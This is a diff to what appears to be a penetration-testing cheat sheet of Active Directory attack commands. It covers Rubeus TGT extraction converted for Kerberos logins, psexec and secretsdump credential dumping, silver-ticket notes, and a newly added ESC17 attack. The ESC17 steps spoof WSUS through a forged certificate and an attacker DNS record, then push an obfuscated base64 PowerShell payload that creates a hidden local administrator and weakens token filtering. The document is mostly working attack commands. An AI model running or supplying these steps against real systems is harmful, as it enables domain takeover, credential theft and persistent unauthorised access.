@@ -228,63 +228,37 @@ getnthash.py -key <aes-hash> {{DOMAIN}}.{{ROOTDNS}}/<targetAccount>
         chapter: "3. Ticket attacks",
         chapter_commands: [
             {
-                "title": "tgtdeleg using Rubeus",
+                "title": "generate TGT ticket with Rubeus",
                 "explanation": "Use 'rubeus.exe' to retrieving a usable TGT ticket from a compromised account and authenticating with Kerberos from the attacker machine.",
                 "language": bash,
-                "command": "./Rubeus.exe tgtdeleg /nowrap # retrieve TGT ticket for the current user",
+                "command": "./Rubeus.exe # tgtdeleg /nowrap - retrieve TGT ticket for the current user",
                 "command_variation": `##### REQUIREMENTS:
 - Rubeus.exe must be available on the target host
-- SPN (Service Principal Name) of the target service must be known
 - Shell access to the target host
-
-# CHECK PRIVILEGES:
-# 1. in order to check the privileges of the account, have an SMB server running on your attacker machine. 
-smbserver.py {sharename} {sharepath} -smb2support
-
-# 2. Then from the victim machine try to access the share with smb, such as:
-//{{LHOST}}/FakeSharePath
-
-# This will tell you the user you are able to authenticate with once the ticket is generated. This is especially interesting with service accounts that don't have the domain prefix.
-
-##### REFERENCE:
-<...>
 
 ##### START exploitation
 
-# ON TARGET HOST:
-# Step 1. run Rubeus.exe on the target host and retrieve the base64 encoded .kirbi file of the current user.
-./Rubeus.exe tgtdeleg /nowrap
+# 1. execute rubeus, retrieve the TGT of the current user
+.\\Rubeus.exe tgtdeleg /nowrap
 
-# Step 2. copy the base64 encoded contents and continue to the attacker machine
-# https://www.youtube.com/watch?v=Jor8DNWLmiM - 49:00
+# 2. copy the content from the terminal and save it to the file "ticket.enc.kirbi" by hand
+...
 
-# ON ATTACKER MACHINE:
-# Step 3. decode the encoded.kirbi file and save it as a decoded.kirbi file
-cat encoded.kirbi | base64 -d > decoded.kirbi
+# 3. cat the content, base64 decode it, save it as "ticket.dec.kirbi"
+cat ticket.enc.kirbi | base64 -d > ticket.dec.kirbi
 
-# Step 4. use msfconsole to convert the .kirbi file to a .ccache file
-msfconsole -x "use auxiliary/admin/kerberos/ticket_converter; set InputPath decoded.kirbi; set OutputPath ticket.ccache"
+# 4. use ticketConverter.py to create the .ccache file
+ticketConverter.py ticket.dec.kirbi ticket.ccache
 
-# use klist to verify the ticket
+# 5. use it for kerberos authentication
+EXPORT KRB5CCNAME=$(pwd)/ticket.ccache
+
+# 6.  use klist to verify the ticket
 klist ticket.ccache
 
-# Step 5. export the KRB5CCNAME environment variable to the location of the .ccache file
-export KRB5CCNAME=$(pwd)/ticket.ccache
-
-# Step 6. synchronize your time with the domain controller to avoid time skew issues (for EXEGOL security distribution)
-faketime "$(rdate -n {{RHOST}} -p | awk '{print $2, $3, $4}' | date -f - "+%Y-%m-%d %H:%M:%S")" zsh
-
-# step 7. authenticate to the target service using the TGT ticket
-psexec.py -k {{DOMAIN}}.{{ROOTDNS}}
-secretsdump.py -k {{DOMAIN}}.{{ROOTDNS}}
-
-##### IMPORTANT FOR MACHINE ACCOUNTS #####
-if you are using a machine account TGT, you will need to enter the machine accounts name + the domain name.
-lets say the FQDN = flight.htb 
-the machine accounts = g0
-
-You will need to run secretsdump as follows:
-secretsdump.py -k g0.flight.htb
+# 7. authenticate to the target service using the TGT ticket
+psexec.py -k {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
+secretsdump.py -k {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
 
 ##### END exploitation`
             },
@@ -294,9 +268,9 @@ secretsdump.py -k g0.flight.htb
                 "language": bash,
                 "command": "# silver ticket attack",
                 "command_variation": `##### REQUIREMENTS:
-# - SPN password hash of the service account
-# - Domain SID
-# - SPN of the service account
+- SPN password hash of the service account
+- Domain SID
+- SPN of the service account
 
 ##### DESCRIPTION
 # A silver ticket attack forges a TGS ticket using the NTLM hash of a service account, granting full access to that service and any other service using the same SPN.
@@ -631,6 +605,46 @@ certipy account -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p "{{PASSWORD}}" -dc-i
 
 # 6. authenticate 
 certipy auth -dc-ip "{{RHOST}}" -pfx 'administrator.pfx' -username 'administrator' -domain "{{DOMAIN}}.{{ROOTDNS}}"
+
+##### END EXPLOITATION`
+            },
+            {
+                "title": "Ticket attacks (certipy)",
+                "explanation": "Use 'certipy' to scan for vulnerable Active Directory Certificate Services (AD CS)",
+                "language": bash,
+                "command": "certipy - ESC17",
+                "command_variation": `##### REQUIREMENTS:
+# it is verified that the CA is vulnerable to the ESC17 template attack, utilizing the following command:
+certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled
+
+##### REFERENCE:
+https://blog.digitrace.de/2026/01/using-adcs-to-attack-https-enabled-wsus-clients/
+https://wither2rebirth.com/reports/htb-Logging
+
+##### START EXPLOITATION
+# 1. identify the WSUS server (if possible)
+wsuks -u {{USERNAME}} -p {{PASSWORD}} -d {{DOMAIN}}.{{ROOTDNS}} --dc-ip {{RHOST}} --only-discover
+
+# or on the host itself ("UseWUServer" must be "0x1")
+reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\WindowsUpdate\\AU
+
+# 2. identify a suitable certificate template (ESC-17)
+certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled
+
+# 2A. OPTIONAL: add the appropriate DNS record that points to your host as the WSUS server (MUST BE DONE CORRECT IN 1 TIME!)
+dnstool -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --record 'A_RECORD_NAME' --action add -t A --data {{LHOST}} {{RHOST}}
+
+# 3. request and convert the certificate
+certipy req -dc-ip {{RHOST}} -u {{USERNAME}} -p {{PASSWORD}} -template <template-name> -target {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -ca {{CA-NAME}} -dns wsus.{{DOMAIN}}.{{ROOTDNS}}
+
+# for usage with wsuks, convert it to pem format
+openssl pkcs12 -in <wsus_hostname>.pfx -out <wsus_hostname>.pem -nodes --passin pass:
+
+# 4. intercept the WSUS traffic - execute the command (add local admin user: tempUserG:DiffPword951) - takes some time, depening on WSUS configuration (e.g. update frequency)
+wsuks --serve-only --WSUS-Server wsus.{{DOMAIN}}.{{ROOTDNS}} --tls-cert <wsus_hostname>.pem -I {{NIC}} -c '/accepteula /s powershell.exe -ExecutionPolicy Bypass -enc bgBlAHQAIAB1AHMAZQByACAAIgB0AGUAbQBwAFUAcwBlAHIARwAiACAAIgBEAGkAZgBmAFAAdwBvAHIAZAA5ADUAMQAiACAALwBhAGQAZAAgADsAIABuAGUAdAAgAGwAbwBjAGEAbABnAHIAbwB1AHAAIABBAGQAbQBpAG4AaQBzAHQAcgBhAHQAbwByAHMAIAAiAHQAZQBtAHAAVQBzAGUAcgBHACIAIAAvAGEAZABkACAAOwAgAHIAZQBnACAAYQBkAGQAIAAiAEgASwBMAE0AXABTAE8ARgBUAFcAQQBSAEUAXABNAGkAYwByAG8AcwBvAGYAdABcAFcAaQBuAGQAbwB3AHMAXABDAHUAcgByAGUAbgB0AFYAZQByAHMAaQBvAG4AXABQAG8AbABpAGMAaQBlAHMAXABTAHkAcwB0AGUAbQAiACAALwB2ACAATABvAGMAYQBsAEEAYwBjAG8AdQBuAHQAVABvAGsAZQBuAEYAaQBsAHQAZQByAFAAbwBsAGkAYwB5ACAALwB0ACAAUgBFAEcAXwBEAFcATwBSAEQAIAAvAGQAIAAxACAALwBmAA=='
+
+# 5. authenticate to WSUS server
+evil-winrm -i {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -u tempUserG -p DiffPword951
 
 ##### END EXPLOITATION`
             },
